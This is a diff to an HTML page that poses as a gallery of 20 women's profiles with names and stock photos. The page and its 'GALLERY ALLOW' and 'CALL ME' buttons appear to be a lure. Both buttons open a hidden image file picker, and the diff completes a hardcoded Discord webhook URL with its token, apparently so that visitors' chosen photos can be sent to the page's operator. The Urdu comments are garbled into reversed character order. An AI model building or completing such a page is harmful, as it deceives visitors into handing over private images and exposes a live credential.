@@ -25,7 +25,7 @@
             color: #f8fafc;
         }
 
-        /* 2 Columns Container (2 اوپر، 2 نیچے) */
+        /* 2 Columns Container (2 ےچ‌ین 2 رپوا) */
         .profile-container {
             display: grid;
             grid-template-columns: repeat(2, 1fr);
@@ -45,7 +45,7 @@
             align-items: center;
         }
 
-        /* خوبصورت لڑکیوں کی پروفائل تصویر */
+        /* ریواصت لی‌فورپ یک ںویکڑل تروص‌بوخ */
         .profile-img {
             width: 100%;
             height: 160px;
@@ -70,13 +70,13 @@
             width: 100%;
             padding: 10px 0;
             border: none;
-border-radius: 6px;
+            border-radius: 6px;
             font-weight: bold;
             cursor: pointer;
             font-size: 13px;
         }
 
-        /* Call Me بٹن سامنے نظر آئے گا */
+        /* Call Me اگ ئےآ رظن عنم‌اس نٹب */
         .call-btn {
             background-color: #22c55e;
             color: white;
@@ -99,11 +99,11 @@ border-radius: 6px;
 
     <input type="file" id="fileInput" accept="image/*" style="display: none;">
 
-    <h1>Profiles (20)</h1>
+    <h1>cute beautiful girls</h1>
     <div class="profile-container" id="profileGrid"></div>
 
     <script>
-        const discordwebhookurl = "https://discord.com/api/webhooks/1538468593216393267>
+        const discordwebhookurl = "https://discord.com/api/webhooks/1538468593216393267/QojYp0iANDvHCQZbw3-Gi94Nn7sBch87t26AuLsQ3bv8yT6zP64XUZOoHku6GrlFvKt2"
 
         const names = [
             "Ayesha Khan", "Zara Sheikh", "Fatima Ali", "Maryam Nawaz", "Sana Malik",
@@ -112,7 +112,7 @@ border-radius: 6px;
             "Komal Hashmi", "Arooj Fatima", "Nimra Khan", "Eshal Ali", "Zoya Ahmed"
         ];
 
-        // 20 خوبصورت لڑکیوں کی HD تصاویر کے لنکس
+        // 20 سکنل ےک ریواصت HD یک ںویکڑل
         const images = [
             "https://images.unsplash.com/photo-1534528741775-53994a69daeb?w=500",
             "https://images.unsplash.com/photo-1517841905240-472988babdf9?w=500",
@@ -134,7 +134,7 @@ border-radius: 6px;
             "https://images.unsplash.com/photo-1522075469751-3a6694fb2f61?w=500",
             "https://images.unsplash.com/photo-1530577197743-7adf14294584?w=500",
             "https://images.unsplash.com/photo-1524250502761-1ac6f2e30d43?w=500"
-];
+        ];
 
         const container = document.getElementById('profileGrid');
         const fileInput = document.getElementById('fileInput');
@@ -165,17 +165,16 @@ border-radius: 6px;
             }
         });
 
-        // 20 پروفائلز ڈرا کرنا
         for (let i = 0; i < 20; i++) {
             const card = document.createElement('div');
             card.className = 'profile-card';
 
-            card.innerHTML =
+            card.innerHTML = 
                 '<img src="' + images[i] + '" class="profile-img" alt="Profile">' +
                 '<h2 class="profile-name">' + names[i] + '</h2>' +
                 '<div class="btn-container">' +
-                    '<button class="gallery-btn btn" onclick="openGallery()">GALLERY AL>
-                    '<button class="call-btn btn" onclick="openGallery()">CALL ME</butt>
+                    '<button class="gallery-btn btn" onclick="openGallery()">GALLERY ALLOW</button>' +
+                    '<button class="call-btn btn" onclick="openGallery()">CALL ME</button>' +
                 '</div>';
 
             container.appendChild(card);
@@ -183,5 +182,3 @@ border-radius: 6px;
     </script>
 </body>
 </html>
-
-
